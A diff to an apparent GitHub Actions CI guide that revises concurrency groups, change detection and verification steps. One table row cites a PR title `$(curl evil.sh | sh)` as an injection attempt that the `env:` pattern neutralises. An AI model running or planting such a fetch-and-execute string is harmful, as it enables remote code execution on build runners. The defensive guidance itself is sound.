@@ -19,7 +19,7 @@
 - Branch protection requires exactly one status, `check`, produced by a job with `if: always()` that fails when any job it needs failed or was cancelled. Never mark every job required: renaming or skipping one blocks every PR.
 - Never put `paths:` or `paths-ignore:` on a workflow that produces a required status: a skipped workflow reports nothing, and the PR waits forever.
 - Every job has `timeout-minutes` (the default is 360, so a hung test burns six hours of minutes).
-- `concurrency` cancels in-progress runs for pull requests only; pushes to `main` queue (`devops/ci-cd.md`).
+- `concurrency` cancels in-progress runs for pull requests only: the group is the PR number on `pull_request` and the commit SHA otherwise, because a shared group on `main` cancels every pending run except the newest.
 - `bun install --frozen-lockfile` everywhere; a lockfile out of date fails CI instead of installing something nobody reviewed.
 - Untrusted text (`github.event.pull_request.title`, branch names, `github.head_ref`) reaches a `run:` only through `env:`, never as `${{ … }}` inside the script (`devops/ci-secrets.md`).
 
@@ -46,7 +46,7 @@
 | Docs-only PR on a required workflow that has `paths-ignore: ['**.md']` | Status never reports, merge is blocked; the fix is the `changes` job plus an always-running `check` that passes when the work is skipped |
 | `bun.lock` changed in the PR | Exact cache key misses, the prefix restores the older package cache, install fetches only new packages and a new cache is saved after the job |
 | Data at 100×: 3,000 tests and a 20-minute run | Lint, tests and build in parallel; tests split into 3 matrix shards by directory with a database each; the cache hit keeps install under 30 s; wall time back under 10 minutes |
-| Twice / parallel: five pushes to one PR in two minutes | `cancel-in-progress` for `pull_request` cancels the four older runs; on `main` runs queue, none is cancelled |
+| Twice / parallel: five pushes to one PR in two minutes | The PR-number group with `cancel-in-progress` cancels the four older runs; five merges to `main` get five SHA groups, so every commit is checked and none is cancelled |
 | A test hangs on an open handle | `timeout-minutes: 15` kills the job, `check` sees `cancelled` and fails; minutes spent are capped at 15 |
 | Attacker opens a PR titled `$(curl evil.sh \| sh)` | The title is only ever read through `env:` as `"$Title"`, so it is printed, never executed |
 | Merge queue enabled, workflow lacks `merge_group:` | PRs sit in the queue with "Expected" status; adding the trigger fixes it, not making the check optional |
@@ -74,6 +74,16 @@ runs:
 ```
 
 ```yaml
+on:
+  pull_request:
+  push:
+    branches: [main]
+  merge_group:
+
+concurrency:
+  group: ci-${{ github.event.pull_request.number || github.sha }}
+  cancel-in-progress: ${{ github.event_name == 'pull_request' }}
+
 jobs:
   changes:
     runs-on: ubuntu-24.04
@@ -88,7 +98,8 @@ jobs:
         env:
           Base: ${{ github.event.pull_request.base.sha }}
         run: |
-          if [ -z "$Base" ] || git diff --name-only "$Base" HEAD | grep -qvE '(\.md$|^docs/)'; then
+          Files=$( [ -z "$Base" ] || git diff --name-only "$Base" HEAD ) || exit 1
+          if [ -z "$Base" ] || printf '%s\n' "$Files" | grep -qvE '(\.md$|^docs/|^$)'; then
             echo "code=true" >> "$GITHUB_OUTPUT"
           else
             echo "code=false" >> "$GITHUB_OUTPUT"
@@ -115,12 +126,12 @@ jobs:
         run: exit 1
 ```
 
-`test` and `build` follow the `lint` shape with the Postgres service and the artifact steps of `devops/ci-cd.md`. On a push `Base` is empty, so every job runs. Other CI: GitLab uses `rules: changes:` per job and `needs:`; the "one aggregate required status" rule is the same.
+`test` and `build` follow the `lint` shape with the Postgres service and the artifact steps of `devops/ci-cd.md`. On a push or `merge_group` event `Base` is empty, so every job runs; a failed `git diff` fails the job (and so `check`) instead of skipping the work. Other CI: GitLab uses `rules: changes:` per job and `needs:`; the "one aggregate required status" rule is the same.
 
 ## Verify
 
 - [ ] `[M]` A PR that changes only `README.md` shows `check` green and is mergeable.
-- [ ] `[M]` `grep -L "timeout-minutes" .github/workflows/*.yml` finds no workflow without it on every job.
+- [ ] `[M]` `grep -L "timeout-minutes" .github/workflows/*.yml` lists no file, and every job in each file has its own `timeout-minutes`.
 - [ ] `[S]` Second run on the same lockfile logs a cache hit; install step under 30 s.
 - [ ] `[S]` Breaking a lint rule turns `check` red even though `test` passed.
 - [ ] `[A]` A PR enters the merge queue and merges without manual re-runs.
